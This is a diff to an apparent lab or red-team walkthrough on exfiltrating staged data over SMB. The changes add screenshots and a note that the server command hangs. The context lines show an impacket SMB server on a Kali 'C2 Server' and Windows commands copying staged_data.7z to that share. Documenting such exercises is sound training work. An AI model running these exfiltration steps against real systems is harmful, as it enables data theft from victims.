@@ -182,16 +182,25 @@ mkdir -p /tmp/smb
 impacket-smbserver share /tmp/smb -smb2support -username transfer -password transfer123
 ```
 
+<img width="868" height="93" alt="image" src="https://github.com/user-attachments/assets/e3e0d627-56ea-4beb-8736-7bd7718b4efa" />
+
+It will be left hanging, that is normal and means it is successfully running.
+
 **On Windows (Target) — Authenticate and Transfer:**
 ```cmd
 net use \\10.0.17.67\share /user:transfer transfer123
 copy C:\temp\staged_data.7z \\10.0.17.67\share\staged_data.7z
 ```
+<img width="1092" height="189" alt="image" src="https://github.com/user-attachments/assets/3bc1937a-c389-4eff-8288-65c2905a498a" />
+
+
 
 **On Kali (C2 Server) — Verify Transfer:**
 ```bash
 ls -lh /tmp/smb/
 ```
+<img width="603" height="136" alt="image" src="https://github.com/user-attachments/assets/378660a2-8ad7-4af4-bcd1-11e0403bf966" />
+
 
 ### Decompress and Verify on C2
 ```bash
@@ -201,5 +210,15 @@ ls -lh
 cat 01_whoami.txt
 ```
 
-### Screenshots
+<img width="645" height="504" alt="image" src="https://github.com/user-attachments/assets/f7f6f9d3-ec6f-4589-9e69-6342a4f7c855" />
+
+<img width="739" height="442" alt="image" src="https://github.com/user-attachments/assets/d8f71bf7-92ad-49a1-8490-aae9d7bfdfab" />
+
+
+
+<img width="1230" height="674" alt="image" src="https://github.com/user-attachments/assets/981fa3ee-20a2-4c3d-81af-7b791a81e44d" />
+
+
+
+
 
